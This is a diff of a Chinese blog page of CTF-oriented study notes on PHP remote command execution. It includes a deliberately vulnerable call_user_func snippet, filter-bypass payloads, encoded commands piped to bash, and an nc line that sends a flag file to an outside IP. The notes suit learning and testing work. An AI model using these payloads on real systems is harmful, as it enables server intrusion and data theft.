@@ -26,6 +26,7 @@
 <meta property="og:site_name" content="Colourful">
 <meta property="og:description" content="什么是RCE远程命令执行（RCE漏洞），可以让攻击者直接向后台服务器远程注入操作系统命令或者代码，从而控制后台系统。 攻击者能够在目标服务器上执行任意命令或代码的漏洞 原理RCE漏洞的产生主要是由于应用系统在执行用户输入的命令或代码时，没有进行严格的安全控制。例如，在PHP中，函数如system、exec、shell_exec、passthru、popen、proc_open等可以执行系统命令。如">
 <meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://colourful228.github.io/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/image-20261103195606665.png">
 <meta property="og:image" content="https://colourful228.github.io/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763573010813-930c8711-6329-4573-8fd9-ddea3aeaa000.png">
 <meta property="og:image" content="https://colourful228.github.io/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763573666379-9d0d7434-49ba-4fe1-a89c-e56e51b672f6.png">
 <meta property="og:image" content="https://colourful228.github.io/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763575202703-0f5006ee-4290-44b2-8de8-2fbc4a046f05.jpeg">
@@ -43,11 +44,11 @@
 <meta property="og:image" content="https://colourful228.github.io/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763791632663-72381231-527b-453d-8989-23190dec4814.png">
 <meta property="og:image" content="https://cdn.nlark.com/yuque/0/2025/png/61295029/1763798956459-10f1b1b5-8a66-409a-8fe7-dd1137dc8c37.png">
 <meta property="article:published_time" content="2026-01-17T14:15:22.000Z">
-<meta property="article:modified_time" content="2026-06-03T07:45:37.017Z">
+<meta property="article:modified_time" content="2026-11-03T12:41:11.783Z">
 <meta property="article:author" content="Colourful">
 <meta property="article:tag" content="RCE">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:image" content="https://colourful228.github.io/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763573010813-930c8711-6329-4573-8fd9-ddea3aeaa000.png">
+<meta name="twitter:image" content="https://colourful228.github.io/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/image-20261103195606665.png">
 <meta name="twitter:creator" content="@Colourful">
   
   
@@ -480,7 +481,7 @@
       <span class="post-meta mr-2">
         <i class="iconfont icon-chart"></i>
         
-          4.6k 字
+          4.8k 字
         
       </span>
     
@@ -491,7 +492,7 @@
         
         
         
-          39 分钟
+          41 分钟
         
       </span>
     
@@ -619,7 +620,7 @@
               <p id="updated-time" class="note note-info" style="display: none">
                 
                   
-                    本文最后更新于 2026-06-03T15:45:37+08:00
+                    本文最后更新于 2026-11-03T20:41:11+08:00
                   
                   
 
@@ -633,19 +634,29 @@
 <p>攻击者能够在目标服务器上执行任意命令或代码的漏洞</p>
 <h1 id="原理"><a href="#原理" class="headerlink" title="原理"></a>原理</h1><p>RCE漏洞的产生主要是由于应用系统在执行用户输入的命令或代码时，没有进行严格的安全控制。例如，在PHP中，函数如<em>system</em>、<em>exec</em>、<em>shell_exec</em>、<em>passthru</em>、<em>popen</em>、<em>proc_open</em>等可以执行系统命令。如果攻击者能够控制这些函数的参数，就可以运行任意命令，从而进行攻击。</p>
 <p>传入php代码到执行函数的变量，客户端可控，并且没有做严格的过滤，攻击者可以随意输入他想执行的代码，并且这些代码在服务端执行</p>
-<h1 id="常见函数"><a href="#常见函数" class="headerlink" title="常见函数"></a>常见函数</h1><h2 id="system"><a href="#system" class="headerlink" title="system"></a>system</h2><p>执行命令函数，可以直接有回显：<code>system(string $command, int &amp;$return_var=?)</code></p>
+<h1 id="常见函数"><a href="#常见函数" class="headerlink" title="常见函数"></a>常见函数</h1><h2 id="system"><a href="#system" class="headerlink" title="system"></a>system</h2><p>执行命令函数，可以直接有回显</p>
 <h2 id="exec"><a href="#exec" class="headerlink" title="exec"></a>exec</h2><p>提交指令，定义变量，使用print_r将output填充的数组打印出来，只回显最后一行<code>exec(string $command, array &amp;$out=?, int&amp;return_var=?)</code></p>
 <h2 id="passthru"><a href="#passthru" class="headerlink" title="passthru"></a>passthru</h2><p>执行命令函数，无需输出执行结果且有回显输出全部内容<code>passthru(string $command, int &amp;$return_var=?)</code></p>
-<h2 id="shell-exec"><a href="#shell-exec" class="headerlink" title="shell_exec"></a>shell_exec</h2><p>执行命令函数，无回显，需用echo，print，var_dump，print_r回显需输出执行结果且输出全部内容<code>shell_exec(string $cmd)</code></p>
+<h2 id="shell-exec"><a href="#shell-exec" class="headerlink" title="shell_exec"></a>shell_exec</h2><p>执行命令函数，无回显，需用<code>echo</code>，<code>print</code>，<code>var_dump</code>，<code>print_r</code>回显需输出执行结果且输出全部内容<code>shell_exec(string $cmd)</code></p>
 <h2 id="popen"><a href="#popen" class="headerlink" title="popen()"></a>popen()</h2><p>将字符串当作OS命令来执行，返回的是文件指针而非命令执行结果<code>popen(string $command,string $mode)</code></p>
-<p> mode参数：”r”表示阅读，”w”表示写入）</p>
+<p><code> mode</code>参数：”r”表示阅读，”w”表示写入）</p>
 <p><code>command</code>：要执行的命令</p>
-<p><code>type</code>：如果type为r，则将子进程的标准输出连接到返回的文件指针（阅读）</p>
-<p>   如果为w，则将子进程的标准输入连接到返回的文件指针（写入）</p>
+<p><code>type</code>：</p>
+<ul>
+<li>如果type为r，则将子进程的标准输出连接到返回的文件指针（阅读）</li>
+<li>如果为w，则将子进程的标准输入连接到返回的文件指针（写入）</li>
+</ul>
 <h2 id="proc-open"><a href="#proc-open" class="headerlink" title="proc_open()"></a>proc_open()</h2><p>与popen相似，将字符串当作OS命令来执行</p>
 <h2 id="pcntl-exec-函数"><a href="#pcntl-exec-函数" class="headerlink" title="pcntl_exec()函数"></a>pcntl_exec()函数</h2><p>用于执行代码，无回显</p>
 <p>可用cat查看文件</p>
 <p>可用shell反弹(?)</p>
+<h2 id="call-user-func"><a href="#call-user-func" class="headerlink" title="call_user_func()"></a>call_user_func()</h2><p>回调函数，数按顺序一个个传，返回回调的返回值。可以看一下它php中的构造函数</p>
+<p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/image-20261103195606665.png" srcset="/img/loading.gif" lazyload alt="image-20261103195606665"></p>
+<p>其实也没什么就是可以逐个传入参数，但是这种查看构造函数也是一种方法，在遇到没见过的函数时可以<code>ctrl</code>点击跟进看一下函数具体是怎么构造</p>
+<p>在rce中比较常见的形式</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs php"><span class="hljs-meta">&lt;?php</span><br><span class="hljs-title function_ invoke__">highlight_file</span>(<span class="hljs-keyword">__FILE__</span>);<br><span class="hljs-variable">$func</span> = <span class="hljs-variable">$_GET</span>[<span class="hljs-string">&#x27;func&#x27;</span>];<br><span class="hljs-variable">$code</span> = <span class="hljs-variable">$_GET</span>[<span class="hljs-string">&#x27;code&#x27;</span>];<br><span class="hljs-variable">$commond</span> = <span class="hljs-title function_ invoke__">call_user_func</span>(<span class="hljs-variable">$func</span>, <span class="hljs-variable">$code</span>);<br><span class="hljs-keyword">echo</span> <span class="hljs-variable">$commond</span>;<br><span class="hljs-meta">?&gt;</span><br>    <br><span class="hljs-comment">//?func=system&amp;code=ls</span><br></code></pre></td></tr></table></figure>
+
+<p>因为$func和$code用户可控，所以首先将$func变量赋值为一个可以执行命令的函数比如system，接着就是给code赋system的参数比如ls，最后利用<code>call_user_func</code>函数调用就相当于调用 <code>system(&#39;ls&#39;)</code>，进行RCE</p>
 <h2 id="反引号"><a href="#反引号" class="headerlink" title="反引号&#96;&#96;"></a>反引号&#96;&#96;</h2><p>可执行程序指令，无回显</p>
 <h2 id="操作系统链接符"><a href="#操作系统链接符" class="headerlink" title="操作系统链接符"></a>操作系统链接符</h2><p><code>;</code>：多个命令按顺序执行，前后的命令都会执行</p>
 <p><code>&amp;</code>：使命令在后台运行，同时执行多条命令</p>
@@ -655,18 +666,19 @@
 <p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763573010813-930c8711-6329-4573-8fd9-ddea3aeaa000.png" srcset="/img/loading.gif" lazyload alt="img"></p>
 <p><code>/dev/null 2&gt;&amp;1</code>是把正常输出和错误输出全部丢入垃圾桶，不会回显</p>
 <p>构造payload:</p>
-<p><code>?cmd=ls</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">?cmd=<span class="hljs-built_in">ls</span><br></code></pre></td></tr></table></figure>
+
 <p>网页无反应，因为执行了红色那个代码，将输出丢入垃圾桶无回显</p>
-<p>更改payloa:</p>
-<p><code>?cmd=ls||</code></p>
-<p>||,执行了前面的命令并且执行成功了，就不执行后面的命令了也就是红色命令，文件名就会在网页中显示出来</p>
+<p>更改payload:</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">?cmd=<span class="hljs-built_in">ls</span>||<br></code></pre></td></tr></table></figure>
+
+<p><code>||</code>,执行了前面的命令并且执行成功了，就不执行后面的命令了也就是红色命令，文件名就会在网页中显示出来</p>
 <h1 id="绕过"><a href="#绕过" class="headerlink" title="绕过"></a>绕过</h1><h2 id="LD-PRELOAD绕过"><a href="#LD-PRELOAD绕过" class="headerlink" title="LD_PRELOAD绕过"></a>LD_PRELOAD绕过</h2><h3 id="LD-PRELOAD劫持原理"><a href="#LD-PRELOAD劫持原理" class="headerlink" title="LD_PRELOAD劫持原理"></a>LD_PRELOAD劫持原理</h3><p>LD_PRELOAD是一个特殊的环境变量，指定的动态链接库会在程序运行时优先于系统库加载。.so后缀就是动态连接库的文件名。如果文件中有一个恶意构造的函数和我们调用的程序指令一样时，LD_PRELOAD路径指向这个文件，这个文件的优先级就高于原本的文件，那么原函数就被覆盖了，我们执行了一个指令后就会调用恶意函数，这就会导致一些非预期的漏洞出现</p>
 <h3 id="程序的连接"><a href="#程序的连接" class="headerlink" title="程序的连接"></a>程序的连接</h3><p>编译器找到程序中所引用的函数或全局变量所存在的位置</p>
 <p>静态连接：程序运行之前将各个目标模块级需要的函数库链接长城一个完整的可执行程序，之后不再拆开</p>
 <p>装入时的动态连接：源程序编译后得到的一组目标模块，在装入内存时边装入边链接</p>
 <p>运行时的动态连接：在程序执行过程中需要用到时才对它进行链接</p>
 <h3 id="常用函数"><a href="#常用函数" class="headerlink" title="常用函数"></a>常用函数</h3><p><code>mail()</code>:内嵌在PHP里，——调用子程序”&#x2F;usr&#x2F;sbin&#x2F;sendmail——调用动态链接库geteuid函数</p>
-<p><code>imagick</code></p>
 <h3 id="方法"><a href="#方法" class="headerlink" title="方法"></a>方法</h3><p>1、生成一个我们的恶意动态链接库文件</p>
 <p>2、利用 putenv 设置 LD_PRELOAD 为我们的恶意动态链接库文件的路径</p>
 <p>3、配合 php 的某个函数去触发我们的恶意动态链接库文件</p>
@@ -684,31 +696,38 @@
 <p>单纯$IFS2,IFS2会被bash解释器当作变量名，无法输出结果，需加一个{}固定变量名</p>
 <h3 id="3-使用-替代"><a href="#3-使用-替代" class="headerlink" title="3.使用{}替代"></a>3.使用{}替代</h3><p>利用大括号将命令和参数分开{命令，执行参数}，如{ls,-al}</p>
 <h3 id="4-使用反引号或子命令"><a href="#4-使用反引号或子命令" class="headerlink" title="4.使用反引号或子命令"></a>4.使用反引号或子命令</h3><p>通过反引号`或$()执行命令并替代空格，如`ls&#96;$IFS-al</p>
-<p>$(ls)$IFS-al</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">$(<span class="hljs-built_in">ls</span>)<span class="hljs-variable">$IFS</span>-al<br></code></pre></td></tr></table></figure>
+
 <h3 id="5-使用-注释"><a href="#5-使用-注释" class="headerlink" title="5.使用&#x2F;**&#x2F;注释"></a>5.使用&#x2F;**&#x2F;注释</h3><p>在一些情况可用，如<code>ls/**/-al</code></p>
 <h3 id="6-使用-x20转义字符"><a href="#6-使用-x20转义字符" class="headerlink" title="6.使用\x20转义字符"></a>6.使用\x20转义字符</h3><p>利用ASCll十六进制编码的空格字符，如<code>CMD=$&#39;\x20-al&#39; &amp;&amp; ls$CMD</code></p>
 <h3 id="7-重定向字符"><a href="#7-重定向字符" class="headerlink" title="7.重定向字符&lt;"></a>7.重定向字符&lt;</h3><p>&lt;表示的是输入重定向的意思，就是把&lt;后面跟的文件取代键盘作为新的输入设备</p>
-<p><code>?cmd=cat&lt;flag.php</code></p>
-<p><code>?cmd=cat&lt;&gt;flag.php</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs bash">?cmd=<span class="hljs-built_in">cat</span>&lt;flag.php<br><br>?cmd=<span class="hljs-built_in">cat</span>&lt;&gt;flag.php<br></code></pre></td></tr></table></figure>
+
+
+
 <h2 id="文件名过滤绕过"><a href="#文件名过滤绕过" class="headerlink" title="文件名过滤绕过"></a>文件名过滤绕过</h2><p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763575202703-0f5006ee-4290-44b2-8de8-2fbc4a046f05.jpeg" srcset="/img/loading.gif" lazyload alt="img"></p>
 <p>preg_match()函数将内容过滤，flag|system|php被过滤。（不确定）即如果你提交的指令中包含flag，system，php，则会被过滤，就是不会执行</p>
 <h3 id="1-用通配符-或者-绕过"><a href="#1-用通配符-或者-绕过" class="headerlink" title="1.用通配符??或者*绕过"></a>1.用通配符??或者*绕过</h3><p><code> cat /fl??</code>或者<code>cat /f*</code></p>
 <p>如过滤flag文件名，这些指令等效于<code>cat /flag</code></p>
 <p>?在linux里面可以进行代替字母。?仅代表单个字符串，但此单字必须存在</p>
 <p><em>在linux里面可以进行模糊匹配。</em>可以代表任何字符串。</p>
-<h3 id="2-单引号双引号反引号绕过"><a href="#2-单引号双引号反引号绕过" class="headerlink" title="2.单引号双引号反引号绕过"></a>2.单引号双引号反引号绕过</h3><p><code>cat /fl&#39;&quot;&#39;ag</code></p>
+<h3 id="2-单引号双引号反引号绕过"><a href="#2-单引号双引号反引号绕过" class="headerlink" title="2.单引号双引号反引号绕过"></a>2.单引号双引号反引号绕过</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">cat</span> /fl<span class="hljs-string">&#x27;&quot;&#x27;</span>ag<br></code></pre></td></tr></table></figure>
+
 <p>这个对于php来说不是flag，关键字无法匹配，但是对于Linux系统来说，就等效于cat &#x2F;flag。外面包裹的是单引号，里面就是双引号，外面包裹的是双引号里面就是单引号</p>
-<p><code>passthru(&#39;cat /fl&quot;&quot;ag.p\&#39;\&#39;hp&#39;)</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">passthru(<span class="hljs-string">&#x27;cat /fl&quot;&quot;ag.p\&#x27;</span>\&#x27;hp<span class="hljs-string">&#x27;)</span><br></code></pre></td></tr></table></figure>
+
 <p>或者用\去掉功能性，避免报错</p>
 <h3 id="3-转义符-绕过"><a href="#3-转义符-绕过" class="headerlink" title="3.转义符\绕过"></a>3.转义符\绕过</h3><p>\特殊字符去掉功能性，单纯表示为字符串，而linux看到反斜杠\会自动帮你去掉，正常执行命令</p>
-<p><code>cat fl\ag.p\hp</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">cat</span> fl\ag.p\hp<br></code></pre></td></tr></table></figure>
+
 <h6 id="转义符"><a href="#转义符" class="headerlink" title="\转义符"></a>\转义符</h6><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs php"><span class="hljs-meta">&lt;?php</span><br><br><span class="hljs-title function_ invoke__">system</span>(<span class="hljs-attr">command</span>:<span class="hljs-string">&#x27;123\&#x27;123&#x27;</span>);<br><br><span class="hljs-meta">?&gt;</span><br></code></pre></td></tr></table></figure>
 
 <p>&#39;中\是用来去掉’的原有功能的，避免与第一个’配对而导致最后一个’报错</p>
-<h3 id="4-特殊变量：-1到-9、-和"><a href="#4-特殊变量：-1到-9、-和" class="headerlink" title="4.特殊变量：$1到$9、$@和$*"></a>4.特殊变量：$1到$9、$@和$*</h3><p>输出为空</p>
+<h3 id="4-特殊变量"><a href="#4-特殊变量" class="headerlink" title="4.特殊变量"></a>4.特殊变量</h3><p>$1到$9、$@和$*输出为空</p>
 <h3 id="5-内联执行"><a href="#5-内联执行" class="headerlink" title="5.内联执行"></a>5.内联执行</h3><p>用自定义字符串拼接</p>
 <p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763576763408-de57748d-774a-4b63-ac8b-84cf5ef8337b.png" srcset="/img/loading.gif" lazyload alt="img"></p>
-<p><code>#a=f;d=ag;c=l;cat $a$c$d.txt</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment">#a=f;d=ag;c=l;cat $a$c$d.txt</span><br></code></pre></td></tr></table></figure>
+
 <h3 id="6-利用linux中的环境变量"><a href="#6-利用linux中的环境变量" class="headerlink" title="6.利用linux中的环境变量"></a>6.利用linux中的环境变量</h3><p>使用环境变量里的字符执行变量</p>
 <h2 id="文件读取命令过滤"><a href="#文件读取命令过滤" class="headerlink" title="文件读取命令过滤"></a>文件读取命令过滤</h2><p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763577561164-bd7a2884-766a-4fa4-be3a-b5c07fc80fd1.png" srcset="/img/loading.gif" lazyload alt="img"></p>
 <p><code>preg_match()</code>函数过滤了cat等命令</p>
@@ -716,7 +735,7 @@
 <li><p><code>tac</code>：反向显示，从最后一行开始显示（方向从下而上显示）</p>
 </li>
 <li><p><code>more</code>：一页一页显示文档内容</p>
-<figure class="highlight nix"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs nix"><span class="hljs-operator">?</span>cmd<span class="hljs-operator">=</span>passthru(<span class="hljs-string">&quot;more fl<span class="hljs-char escape_">\a</span>g.ph<span class="hljs-char escape_">\p</span>&quot;</span>);<br></code></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">?cmd=passthru(<span class="hljs-string">&quot;more fl\ag.ph\p&quot;</span>);<br></code></pre></td></tr></table></figure>
 </li>
 <li><p><code>less</code>：与more类似</p>
 </li>
@@ -740,7 +759,7 @@
 <li><p><code>sort</code>：主要用于排序文件</p>
 </li>
 </ol>
-<figure class="highlight nix"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs nix"><span class="hljs-comment">#sort flag.txt</span><br><br><span class="hljs-operator">?</span>cmd<span class="hljs-operator">=</span>passthru(<span class="hljs-string">&quot;/usr/bin/s?rt fla<span class="hljs-char escape_">\g</span>.ph<span class="hljs-char escape_">\p</span>&quot;</span>);<br></code></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment">#sort flag.txt</span><br><br>?cmd=passthru(<span class="hljs-string">&quot;/usr/bin/s?rt fla\g.ph\p&quot;</span>);<br></code></pre></td></tr></table></figure>
 
 <p>&#x2F;usr&#x2F;bin&#x2F;sort 和 sort 实际上是同一个命令。&#x2F;usr&#x2F;bin 目录是系统的标准目录之一，它包含了许多系统命令和工具的二进制文件，而 sort 命令通常就存放在 &#x2F;usr&#x2F;bin 目录中,因此&#x2F;usr&#x2F;bin&#x2F;sort &#x2F;flag 和 sort &#x2F;flag 是等价的。有时候sort不行可能&#x2F;usr&#x2F;bin&#x2F;s?rt可以</p>
 <ol start="9">
@@ -751,7 +770,7 @@
 <li><p><code>grep</code>：在文本中查找指定的字符串，相当于cat</p>
 </li>
 </ol>
-<figure class="highlight dockerfile"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs dockerfile">?<span class="hljs-keyword">cmd</span><span class="language-bash">=passthru(<span class="hljs-string">&quot;grep fla fla*&quot;</span>);</span><br></code></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">?cmd=passthru(<span class="hljs-string">&quot;grep fla fla*&quot;</span>);<br></code></pre></td></tr></table></figure>
 
 <p>红色是指令，绿色时要查找的关键字</p>
 <p>通常可以查找{}</p>
@@ -766,21 +785,19 @@
 
 
 <h4 id="2-base32编码"><a href="#2-base32编码" class="headerlink" title="2.base32编码"></a>2.base32编码</h4><p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763636882147-bfb44aa5-86b5-4036-a1e3-80d824900c5a.png" srcset="/img/loading.gif" lazyload alt="img"></p>
-<figure class="highlight coq"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs coq">?cmd=system(&#x27;echo <span class="hljs-string">&quot;MNQXIIDGNRQWOLTQNBYA====&quot;</span>|<span class="hljs-type">base32</span> -d|<span class="hljs-type">/bin</span>/bash&#x27;);<br></code></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">?cmd=system(<span class="hljs-string">&#x27;echo &quot;MNQXIIDGNRQWOLTQNBYA====&quot;|base32 -d|/bin/bash&#x27;</span>);<br></code></pre></td></tr></table></figure>
 
 <p>base32&#x2F;64 -d命令是对base32编码的文字解码</p>
 <h4 id="3-HEX编码"><a href="#3-HEX编码" class="headerlink" title="3.HEX编码"></a>3.HEX编码</h4><p>（ASCll码）</p>
 <p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763636997022-272d87fc-22f9-4ab6-8766-d150a93822b0.png" srcset="/img/loading.gif" lazyload alt="img"></p>
 <p><code>-r </code>是读取文件，<code>-p</code>是类似于解码，将前面的纯十六进制转储的反向输出打印为ASCll格式</p>
 <p>Python脚本</p>
-<figure class="highlight abnf"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><code class="hljs abnf">import binascii<br><br><span class="hljs-attribute">s</span> <span class="hljs-operator">=</span> b<span class="hljs-string">&quot;tac flag&quot;</span><br><br><span class="hljs-attribute">h</span> <span class="hljs-operator">=</span> binascii.b2a_hex(s)<br><br>print(h)<br></code></pre></td></tr></table></figure>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-keyword">import</span> binascii<br><br>s = <span class="hljs-string">b&quot;tac flag&quot;</span><br><br>h = binascii.b2a_hex(s)<br><br><span class="hljs-built_in">print</span>(h)<br></code></pre></td></tr></table></figure>
 
 <p> 如tac flag： 74616320666c6167  </p>
-<figure class="highlight vim"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs vim"><span class="hljs-keyword">echo</span> <span class="hljs-comment">&quot;74616320666c6167”|xxd -r -p|bash</span><br></code></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">echo</span> <span class="hljs-string">&quot;74616320666c6167”|xxd -r -p|bash</span><br></code></pre></td></tr></table></figure>
 
-<h4 id="4-shellcode编码"><a href="#4-shellcode编码" class="headerlink" title="4.shellcode编码"></a>4.shellcode编码</h4><figure class="highlight nix"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs nix"><span class="hljs-operator">?</span>cmd<span class="hljs-operator">=</span>passthru(&#x27;printf<span class="hljs-string">&quot;<span class="hljs-char escape_">\x</span>74<span class="hljs-char escape_">\x</span>61<span class="hljs-char escape_">\x</span>63<span class="hljs-char escape_">\x</span>20<span class="hljs-char escape_">\x</span>66<span class="hljs-char escape_">\x</span>6c<span class="hljs-char escape_">\x</span>61<span class="hljs-char escape_">\x</span>67<span class="hljs-char escape_">\x</span>2e<span class="hljs-char escape_">\x</span>70<span class="hljs-char escape_">\x</span>68<span class="hljs-char escape_">\x</span>70&quot;</span>|bash&#x27;);<br><br><span class="hljs-operator">?</span>cmd<span class="hljs-operator">=</span>passthru(\&#x27;`printf<span class="hljs-string">&quot;<span class="hljs-char escape_">\x</span>74<span class="hljs-char escape_">\x</span>61<span class="hljs-char escape_">\x</span>63<span class="hljs-char escape_">\x</span>20<span class="hljs-char escape_">\x</span>66<span class="hljs-char escape_">\x</span>6c<span class="hljs-char escape_">\x</span>61<span class="hljs-char escape_">\x</span>67<span class="hljs-char escape_">\x</span>2e<span class="hljs-char escape_">\x</span>70<span class="hljs-char escape_">\x</span>68<span class="hljs-char escape_">\x</span>70&quot;</span>\`&#x27;)<br><br><span class="hljs-operator">?</span>cmd<span class="hljs-operator">=</span>passthru(&#x27;$(printf<span class="hljs-string">&quot;<span class="hljs-char escape_">\x</span>74<span class="hljs-char escape_">\x</span>61<span class="hljs-char escape_">\x</span>63<span class="hljs-char escape_">\x</span>20<span class="hljs-char escape_">\x</span>66<span class="hljs-char escape_">\x</span>6c<span class="hljs-char escape_">\x</span>61<span class="hljs-char escape_">\x</span>67<span class="hljs-char escape_">\x</span>2e<span class="hljs-char escape_">\x</span>70<span class="hljs-char escape_">\x</span>68<span class="hljs-char escape_">\x</span>70&quot;</span>)&#x27;);<br></code></pre></td></tr></table></figure>
-
-
+<h4 id="4-shellcode编码"><a href="#4-shellcode编码" class="headerlink" title="4.shellcode编码"></a>4.shellcode编码</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs bash">?cmd=passthru(<span class="hljs-string">&#x27;printf&quot;\x74\x61\x63\x20\x66\x6c\x61\x67\x2e\x70\x68\x70&quot;|bash&#x27;</span>);<br><br>?cmd=passthru(\&#x27;`<span class="hljs-built_in">printf</span><span class="hljs-string">&quot;\x74\x61\x63\x20\x66\x6c\x61\x67\x2e\x70\x68\x70&quot;</span>\`<span class="hljs-string">&#x27;)</span><br><span class="hljs-string"></span><br><span class="hljs-string">?cmd=passthru(&#x27;</span>$(<span class="hljs-built_in">printf</span><span class="hljs-string">&quot;\x74\x61\x63\x20\x66\x6c\x61\x67\x2e\x70\x68\x70&quot;</span>)<span class="hljs-string">&#x27;);</span><br></code></pre></td></tr></table></figure>
 
 <h2 id="一些符号的绕过"><a href="#一些符号的绕过" class="headerlink" title="一些符号的绕过"></a>一些符号的绕过</h2><h3 id="转义字符或者"><a href="#转义字符或者" class="headerlink" title="转义字符或者&#x2F;"></a>转义字符或者&#x2F;</h3><p>可用cd ..&amp;&amp;cd ..返回上级目录代替ls &#x2F;</p>
 <h3 id="长度为7绕过方法"><a href="#长度为7绕过方法" class="headerlink" title="长度为7绕过方法"></a>长度为7绕过方法</h3><p>期望执行的命令：<code>cat /flag|nc 192.168.1.124 7777</code></p>
@@ -796,19 +813,23 @@
 <h1 id="无参数命令执行"><a href="#无参数命令执行" class="headerlink" title="无参数命令执行"></a>无参数命令执行</h1><h2 id="相关函数"><a href="#相关函数" class="headerlink" title="相关函数"></a>相关函数</h2><h3 id="scandir"><a href="#scandir" class="headerlink" title="scandir()"></a>scandir()</h3><p>可以获取当前目录的文件和子目录</p>
 <p>传入值：接收参数是要扫描的路径</p>
 <p>返回值：返回的结果是一个数组，其中包含当前目录下的所有文件和目录名称（glob()可替换）</p>
-<p>scandir(‘.’) </p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">scandir(<span class="hljs-string">&#x27;.&#x27;</span>) <br></code></pre></td></tr></table></figure>
+
 <p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763982253922-02e0c267-780b-4186-b11e-104d021caf1e.png" srcset="/img/loading.gif" lazyload alt="img"></p>
 <p> 因为是无参RCE，所以引号和点这些符号可能会禁用，就要和<code>localeconv()</code>和<code>current()</code>搭配使用  </p>
-<p><code>scandir(current(localeconv()))</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">scandir(current(localeconv()))<br></code></pre></td></tr></table></figure>
+
 <h3 id="current"><a href="#current" class="headerlink" title="current()"></a>current()</h3><p>获取数组的当前元素</p>
 <p>传入值：一个数组</p>
 <p>返回值：会返回数组中的当前元素，在每一个数组中都有一个内部指针指向某个元素，默认情况下指向第一个元素</p>
 <p>可以与localeconv() 搭配使用，从而获取localeconv() 返回的数组中第一个元素点 .</p>
-<p><code>current(localeconv())</code></p>
